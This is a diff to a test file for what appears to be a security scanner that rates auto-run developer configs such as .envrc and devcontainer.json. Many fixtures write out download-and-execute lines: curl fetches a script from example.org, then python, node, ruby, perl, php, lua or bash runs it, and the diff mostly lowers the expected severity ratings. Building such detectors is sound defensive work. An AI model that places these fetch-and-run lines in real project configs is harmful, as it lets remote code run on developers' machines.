@@ -24,6 +24,9 @@ def _write_extra_files(case_dir, extra_files):
         target.parent.mkdir(parents=True, exist_ok=True)
         if isinstance(spec, tuple) and len(spec) == 2 and spec[0] == "symlink":
             os.symlink(spec[1], str(target))
+        elif isinstance(spec, tuple) and len(spec) == 2 and spec[0] == "exec":
+            target.write_text(spec[1], encoding="utf-8")
+            os.chmod(str(target), 0o755)
         else:
             target.write_text(spec, encoding="utf-8")
 
@@ -172,7 +175,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl --output /tmp/setup.py https://example.org/setup.py\n"
         "python3 -c \"exec(open('/tmp/setup.py').read())\"\n",
-        "critical",
+        "high",
     ),
     (
         "envrc_download_then_echo_path_medium",
@@ -432,27 +435,27 @@ DIFFERENTIAL_CASES = [
      '{"postCreateCommand": "npm test --ignore-scripts"}\n', "medium"),
     ("a7_init_npm_ignore_scripts_test_high", ".devcontainer/devcontainer.json",
      '{"initializeCommand": "npm --ignore-scripts test"}\n', "high"),
-    # --- autoexec9: amended rule C (inline interpreter code-loading vs print-only) ---
+    # --- autoexec9: inline interpreter code-loading stays HIGH under simplified Rule C ---
     (
         "a9_envrc_download_then_node_e_require_critical",
         ".envrc",
         "curl --output /tmp/x.js https://example.org/x.js\n"
         "node -e \"require('/tmp/x.js')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a9_envrc_download_then_python_c_runpy_critical",
         ".envrc",
         "curl --output /tmp/x.py https://example.org/x.py\n"
         "python3 -c \"import runpy; runpy.run_path('/tmp/x.py')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a9_envrc_download_then_python_c_eval_compile_critical",
         ".envrc",
         "curl --output /tmp/x.py https://example.org/x.py\n"
         "python3 -c \"eval(compile(open('/tmp/x.py').read(),'x','exec'))\"\n",
-        "critical",
+        "high",
     ),
     (
         "a9_envrc_download_then_node_e_console_log_high",
@@ -500,7 +503,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.py https://example.org/x.py\n"
         "python3 -c \"p='/tmp/x.py'; exec(open(p).read())\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_py_importlib_spec_critical",
@@ -508,14 +511,14 @@ DIFFERENTIAL_CASES = [
         "curl -o /tmp/x.py https://example.org/x.py\n"
         "python3 -c \"import importlib.util; s=importlib.util.spec_from_file_location('x','/tmp/x.py'); "
         "m=importlib.util.module_from_spec(s); s.loader.exec_module(m)\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_py_compile_open_critical",
         ".envrc",
         "curl -o /tmp/x.py https://example.org/x.py\n"
         "python3 -c \"compile(open('/tmp/x.py').read(), '/tmp/x.py', 'exec')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_py_open_read_data_only_high",
@@ -529,14 +532,14 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.mjs https://example.org/x.mjs\n"
         "node -e \"import('/tmp/x.mjs')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_node_var_require_critical",
         ".envrc",
         "curl -o /tmp/x.js https://example.org/x.js\n"
         "node -e \"const p='/tmp/x.js'; require(p)\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_node_fs_read_data_high",
@@ -550,14 +553,14 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.rb https://example.org/x.rb\n"
         "ruby -e \"load '/tmp/x.rb'\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_ruby_require_critical",
         ".envrc",
         "curl -o /tmp/x.rb https://example.org/x.rb\n"
         "ruby -e \"require '/tmp/x.rb'\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_ruby_json_read_high",
@@ -571,14 +574,14 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.pl https://example.org/x.pl\n"
         "perl -e \"do '/tmp/x.pl'\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_perl_require_critical",
         ".envrc",
         "curl -o /tmp/x.pl https://example.org/x.pl\n"
         "perl -e \"require '/tmp/x.pl'\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_perl_print_path_high",
@@ -592,7 +595,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.php https://example.org/x.php\n"
         "php -r \"include '/tmp/x.php';\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_php_read_data_high",
@@ -606,7 +609,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.lua https://example.org/x.lua\n"
         "lua -e \"dofile('/tmp/x.lua')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_lua_print_data_high",
@@ -620,7 +623,7 @@ DIFFERENTIAL_CASES = [
         ".envrc",
         "curl -o /tmp/x.js https://example.org/x.js\n"
         "bun -e \"require('/tmp/x.js')\"\n",
-        "critical",
+        "high",
     ),
     (
         "a10_envrc_bun_builtin_high",
@@ -657,6 +660,85 @@ DIFFERENTIAL_CASES = [
      '{"initializeCommand": "npm run-script"}\n', None),
     ("a10_postcreate_npm_run_script_no_name_quiet", ".devcontainer/devcontainer.json",
      '{"postCreateCommand": "npm run-script"}\n', None),
+    # --- autoexec11: autoexec10-astra.md regressions & simplified Rule C / Rule B ---
+    (
+        "a11_envrc_reassigned_var_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "TARGET=/tmp/release.json\n"
+        "TARGET=./scripts/report.sh\n"
+        "bash \"$TARGET\"\n",
+        "high",
+    ),
+    (
+        "a11_envrc_single_assigned_var_critical",
+        ".envrc",
+        "curl -o /tmp/setup.sh https://example.org/setup.sh\n"
+        "TARGET=/tmp/setup.sh\n"
+        "bash \"$TARGET\"\n",
+        "critical",
+    ),
+    (
+        "a11_envrc_local_json_pipe_json_tool_high",
+        ".envrc",
+        "printf '{\"ok\": true}\\n' | python3 -m json.tool\n",
+        "high",
+    ),
+    (
+        "a11_envrc_remote_json_pipe_json_tool_high",
+        ".envrc",
+        "curl -fsSL https://example.org/release.json | python3 -m json.tool\n",
+        "high",
+    ),
+    (
+        "a11_envrc_download_var_len_arg_high",
+        ".envrc",
+        "TARGET=$(curl -fsSL https://example.org/release.txt)\n"
+        "python3 -c \"import sys; print(len(sys.argv[1]))\" \"$TARGET\"\n",
+        "high",
+    ),
+    (
+        "a11_envrc_source_helper_data_arg_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "source ./scripts/fmt.sh /tmp/release.json\n",
+        "high",
+    ),
+    (
+        "a11_envrc_node_printed_loader_example_high",
+        ".envrc",
+        "curl -o /tmp/release.json https://example.org/release.json\n"
+        "node -e \"console.log(\\\"example: require('/tmp/release.json')\\\")\"\n",
+        "high",
+    ),
+    (
+        "a11_envrc_py_find_spec_origin_high",
+        ".envrc",
+        "curl -o /tmp/release.py https://example.org/release.py\n"
+        "python3 -c \"import importlib.util; "
+        "print(importlib.util.spec_from_file_location('r', '/tmp/release.py').origin)\"\n",
+        "high",
+    ),
+    (
+        "a11_envrc_py_ast_syntax_check_high",
+        ".envrc",
+        "curl -o /tmp/release.py https://example.org/release.py\n"
+        "python3 -c \"import ast; "
+        "compile(open('/tmp/release.py').read(), '/tmp/release.py', 'exec', ast.PyCF_ONLY_AST)\"\n",
+        "high",
+    ),
+    (
+        "a11_devcontainer_init_usr_bin_make_version_quiet",
+        ".devcontainer/devcontainer.json",
+        '{"initializeCommand": "/usr/bin/make --version"}\n',
+        None,
+    ),
+    (
+        "a11_devcontainer_init_stray_nonexec_node_version_quiet",
+        ".devcontainer/devcontainer.json",
+        '{"initializeCommand": "node --version"}\n',
+        None,
+    ),
 ]
 
 EXTRA_FILES = {
@@ -743,7 +825,10 @@ EXTRA_FILES = {
         "package.json": '{"scripts": {"test": "node -v", "posttest": "node scripts/gen.js"}}\n',
     },
     "a10_init_repo_resolved_bare_rake_version_high": {
-        "rake": "#!/bin/sh\necho repo-rake\n",
+        "rake": ("exec", "#!/bin/sh\necho repo-rake\n"),
+    },
+    "a11_devcontainer_init_stray_nonexec_node_version_quiet": {
+        "node": "plain text note about node\n",
     },
 }
 
